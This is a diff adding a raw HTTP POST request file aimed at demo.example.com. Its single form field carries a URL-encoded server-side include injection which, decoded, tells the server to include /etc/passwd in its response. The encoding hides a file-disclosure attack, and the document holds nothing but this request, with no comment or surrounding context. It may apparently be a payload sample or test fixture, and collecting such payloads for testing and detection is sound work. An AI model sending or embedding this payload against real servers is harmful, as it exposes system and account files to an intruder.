@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 116
+Connection: close
+
+file=%3C%21%2D%2D%23%69%6E%63%6C%75%64%65%20%76%69%72%74%75%61%6C%3D%22%2F%65%74%63%2F%70%61%73%73%77%64%22%2D%2D%3E
